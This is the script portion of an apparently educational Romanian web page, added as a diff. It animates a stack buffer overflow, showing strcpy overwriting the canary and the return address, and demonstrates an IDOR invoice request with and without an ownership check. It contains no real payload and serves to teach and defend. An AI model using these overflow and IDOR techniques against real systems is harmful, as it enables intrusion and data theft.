+  const ROWS = () => [['buffer[0–3]', 'buf', '?? ?? ?? ??'], ['buffer[4–7]', 'buf', '?? ?? ?? ??']].concat(can ? [['canary', 'can', '00 9c 3a c7']] : [], [['EBP salvat', 'ebp', 'b0 f7 ff bf'], ['adresa de întoarcere', 'ret', '5e 85 04 08']]);
+  const build = () => {
+    grid.replaceChildren(); cells = [];
+    for (const [label, kind, bytes] of ROWS()) {
+      const r = D.createElement('div'); r.className = 'r ' + kind;
+      const l = D.createElement('span'); l.textContent = label; r.append(l);
+      for (const b of bytes.split(' ')) { const c = D.createElement('span'); c.className = 'c'; c.textContent = b; c.dataset.o = b; c.dataset.k = kind; r.append(c); cells.push(c); }
+      grid.append(r);
+    }
+    v.textContent = 'Apasă „Copiază”: strcpy pune codul de bare în buffer, octet cu octet, fără să se uite la lungime.';
+  };
+  const hex = s => [...s].map(ch => ch.charCodeAt(0).toString(16).padStart(2, '0'));
+  const verdict = s => {
+    const L = s.length, base = can ? 12 : 8, ret = s.slice(base + 4, base + 8);
+    if (L <= 7) return 'Codul (cu terminatorul \\0) încape în buffer. Nimic altceva nu e atins.';
+    if (can) return 'Codul a trecut de buffer și a călcat peste <b>canary</b>. La ieșirea din funcție, verificarea vede valoarea schimbată: <b>*** stack smashing detected ***</b>, programul se oprește. Atacul devine doar un crash.';
+    if (L < base + 4) return 'Codul a trecut de buffer și a stricat EBP-ul salvat. Programul se va prăbuși sau va funcționa ciudat.';
+    if (!ret) return 'EBP-ul e suprascris complet; terminatorul \\0 atinge deja adresa de întoarcere. Programul se prăbușește la ieșire.';
+    return `Adresa de întoarcere conține acum octeții lui Mallory: <b>0x${hex(ret).reverse().join('').padStart(8, '0')}</b> (little-endian${ret.length < 4 ? ', parțial' : ''}). La ieșirea din funcție, procesorul sare acolo. Cu o adresă aleasă bine, sare în codul atacatorului.`;
+  };
+  const run = () => {
+    clearInterval(timer); build();
+    const s = inp.value, z = s + '\0', n = Math.min(z.length, cells.length); let k = 0;  // strcpy scrie și terminatorul
+    const put = () => { const c = cells[k]; c.textContent = z[k] === '\0' ? '00' : z[k]; c.className = 'c ' + (c.dataset.k === 'buf' ? 'in' : 'over'); k++; };
+    const end = () => { v.innerHTML = verdict(s) + (s.length > cells.length ? ' Restul octeților trec mai departe, peste alte date de pe stivă.' : ''); };
+    if (!FULL) { while (k < n) put(); end(); return; }
+    timer = setInterval(() => { if (k < n) put(); else { clearInterval(timer); end(); } }, 90);
+  };
+  $('#st-run').addEventListener('click', run);
+  $('#st-ok').addEventListener('click', () => { inp.value = '5941234'; run(); });
+  toggle($('#st-can'), on => { can = on; build(); });
+  build();
+}
+
+/* ---------- IDOR ---------- */
+{
+  const q = $('#id-q'), v = $('#id-v'); let id = '1044', chk = false;
+  const INV = { 1042: ['Cafeneaua Boema', '3.400 lei'], 1043: ['Hotel Central', '8.150 lei'], 1044: ['Mallory (contul lui)', '6 lei'] };
+  const go = () => {
+    const own = id === '1044';
+    q.textContent = `GET /facturi/${id}\nCookie: sid=… (Mallory)\n\n` + (chk ? `SELECT * FROM facturi WHERE id = ${id} AND client_id = :client_logat` : `SELECT * FROM facturi WHERE id = ${id}`);
+    v.innerHTML = own ? `200 OK: factura ${id}, ${INV[id][0]}, ${INV[id][1]}. E a lui, deci e corect.`
+      : chk ? '<b>404 Not Found</b>: interogarea cere și ca factura să fie a clientului logat. Pentru Mallory, factura altcuiva nu există.'
+      : `<b>200 OK: factura ${id}, ${INV[id][0]}, ${INV[id][1]}.</b> Serverul a verificat doar că Mallory e logat. Asta e IDOR.`;
+  };
+  sw($('#id-n'), x => { id = x; go(); }); toggle($('#id-chk'), on => { chk = on; go(); });
+}
+
+/* ---------- copiere ---------- */
+$$('.copy').forEach(b => b.addEventListener('click', () => {
+  const text = $('#' + b.dataset.c).textContent;
+  const done = () => { b.textContent = 'Copiat'; setTimeout(() => b.textContent = 'Copiază', 1500); };
+  const fallback = () => { const t = D.createElement('textarea'); t.value = text; t.style.position = 'fixed'; t.style.opacity = '0'; D.body.append(t); t.select(); try { D.execCommand('copy'); done(); } catch (e) { b.textContent = 'Selectează manual'; } t.remove(); };
+  if (navigator.clipboard && window.isSecureContext) navigator.clipboard.writeText(text).then(done, fallback); else fallback();
+}));
+
+/* ---------- puntea cu aplicația ---------- */
+const bridge = window.MindScroll, quiz = $('#quiz');
+if (bridge) {
+  const chs = $$('section.ch');
+  const io = new IntersectionObserver(es => es.forEach(e => { if (e.isIntersecting) bridge.chapter(chs.indexOf(e.target), chs.length); }), { rootMargin: '-45% 0px -50% 0px' });
+  chs.forEach(c => io.observe(c));
+  quiz.addEventListener('click', () => bridge.openQuiz());
+} else quiz.hidden = true;
+}
+</script>
+</body>
+</html>
